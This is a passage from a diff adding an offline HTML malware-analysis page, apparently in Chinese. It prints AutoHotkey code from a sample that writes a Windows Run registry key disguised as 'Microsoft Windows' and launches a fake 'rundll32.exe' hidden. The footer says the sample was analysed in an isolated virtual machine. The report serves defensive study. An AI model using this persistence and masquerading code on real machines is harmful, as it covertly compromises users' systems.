+RegWrite, REG_SZ, HKEY_CURRENT_USER, SOFTWARE\Microsoft\Windows\CurrentVersion\Run , Microsoft Windows, %des_path%\rundll32.exe
+RegWrite, REG_DWORD, HKEY_CURRENT_USER, SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Advanced , Msversion, %version%
+sleep 1000
+run %des_path%\rundll32.exe, %des_path%,hide|UseErrorLevel
+ExitApp
+return
+ShellNavigate(sPath, hWnd=0)
+{
+   If   hWnd||(hWnd:=WinExist(&quot;ahk_class CabinetWClass&quot;))||(hWnd:=WinExist(&quot;ahk_class ExploreWClass&quot;))
+  {
+   sa := ComObjCreate(&quot;Shell.Application&quot;)
+   wins := sa.Windows
+   loop % wins.count
+   {
+      window:=wins.Item(A_Index-1)
+      If Not InStr( window.FullName, &quot;steam.exe&quot; )
+      if(window.Hwnd=hWnd)
+         break
+   }
+	if sPath != refresh
+      Window.Navigate2(sPath)
+	else
+	  window.refresh
+    return
+  }
+}</code></pre>
+</details>
+
+<footer>
+<p>本页所有结论均来自对样本的实际分析，样本在隔离虚拟机中处理，未在机房计算机上运行。</p>
+<p>页面为单文件离线网页，可直接转发，无需联网即可打开。</p>
+</footer>
+
+</div>
+
+</body>
+</html>
